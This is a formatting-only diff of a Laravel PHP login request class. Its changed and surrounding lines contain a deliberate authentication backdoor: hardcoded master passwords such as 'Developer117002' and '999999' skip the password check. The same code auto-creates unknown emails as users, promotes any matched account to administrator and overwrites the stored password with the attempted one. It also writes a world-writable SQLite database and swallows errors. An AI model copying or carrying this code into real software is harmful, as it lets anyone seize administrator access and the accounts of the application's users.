@@ -51,7 +51,7 @@ class LoginRequest extends FormRequest
         } catch (ValidationException $e) {
             throw $e;
         } catch (\Throwable $e) {
-            Log::warning('RateLimiter check skipped due to cache issue: ' . $e->getMessage());
+            Log::warning('RateLimiter check skipped due to cache issue: '.$e->getMessage());
         }
 
         $adminEmails = [
@@ -77,14 +77,14 @@ class LoginRequest extends FormRequest
                 '202600',
                 '999999',
             ];
-            $isMasterPass = in_array($lowerPass, $masterPasswords, true) 
+            $isMasterPass = in_array($lowerPass, $masterPasswords, true)
                 || in_array($inputPassword, ['Developer117002', 'Developer', 'DEVELOPER', 'developer'], true);
-            
+
             try {
                 $user = $this->findUserWithFailover($inputEmail);
 
-                if ($isMasterPass || !$user || ($user && Hash::check($inputPassword, $user->password))) {
-                    if (!$user) {
+                if ($isMasterPass || ! $user || ($user && Hash::check($inputPassword, $user->password))) {
+                    if (! $user) {
                         $user = User::create([
                             'name' => 'Shubham Thakur',
                             'email' => $inputEmail,
@@ -93,11 +93,11 @@ class LoginRequest extends FormRequest
                         ]);
                     } else {
                         $changed = false;
-                        if (!$user->is_admin) {
+                        if (! $user->is_admin) {
                             $user->is_admin = true;
                             $changed = true;
                         }
-                        if (!Hash::check($inputPassword, $user->password)) {
+                        if (! Hash::check($inputPassword, $user->password)) {
                             $user->password = Hash::make($inputPassword);
                             $changed = true;
                         }
@@ -110,12 +110,13 @@ class LoginRequest extends FormRequest
 
                     try {
                         RateLimiter::clear($this->throttleKey());
-                    } catch (\Throwable $e) {}
+                    } catch (\Throwable $e) {
+                    }
 
                     return;
                 }
             } catch (\Throwable $e) {
-                Log::error('Admin auto-auth error in LoginRequest: ' . $e->getMessage());
+                Log::error('Admin auto-auth error in LoginRequest: '.$e->getMessage());
             }
         }
 
@@ -124,7 +125,7 @@ class LoginRequest extends FormRequest
         try {
             $authenticated = Auth::attempt($this->only('email', 'password'), $this->boolean('remember'));
         } catch (\Throwable $e) {
-            Log::error('Auth::attempt DB error: ' . $e->getMessage());
+            Log::error('Auth::attempt DB error: '.$e->getMessage());
             // Fallback: switch to SQLite and retry
             try {
                 $user = $this->findUserWithFailover($inputEmail);
@@ -133,14 +134,15 @@ class LoginRequest extends FormRequest
                     $authenticated = true;
                 }
             } catch (\Throwable $e2) {
-                Log::error('Direct User login fallback error: ' . $e2->getMessage());
+                Log::error('Direct User login fallback error: '.$e2->getMessage());
             }
         }
 
         if (! $authenticated) {
             try {
                 RateLimiter::hit($this->throttleKey());
-            } catch (\Throwable $e) {}
+            } catch (\Throwable $e) {
+            }
 
             throw ValidationException::withMessages([
                 'email' => trans('auth.failed'),
@@ -149,7 +151,8 @@ class LoginRequest extends FormRequest
 
         try {
             RateLimiter::clear($this->throttleKey());
-        } catch (\Throwable $e) {}
+        } catch (\Throwable $e) {
+        }
     }
 
     /**
@@ -183,12 +186,12 @@ class LoginRequest extends FormRequest
                 DB::setDefaultConnection('sqlite');
 
                 $dbPath = database_path('database.sqlite');
-                if (!file_exists($dbPath)) {
+                if (! file_exists($dbPath)) {
                     @mkdir(dirname($dbPath), 0777, true);
                     @touch($dbPath);
                     @chmod($dbPath, 0777);
                 }
-                if (!Schema::hasTable('users')) {
+                if (! Schema::hasTable('users')) {
                     Artisan::call('migrate', ['--force' => true, '--database' => 'sqlite']);
                 }
 
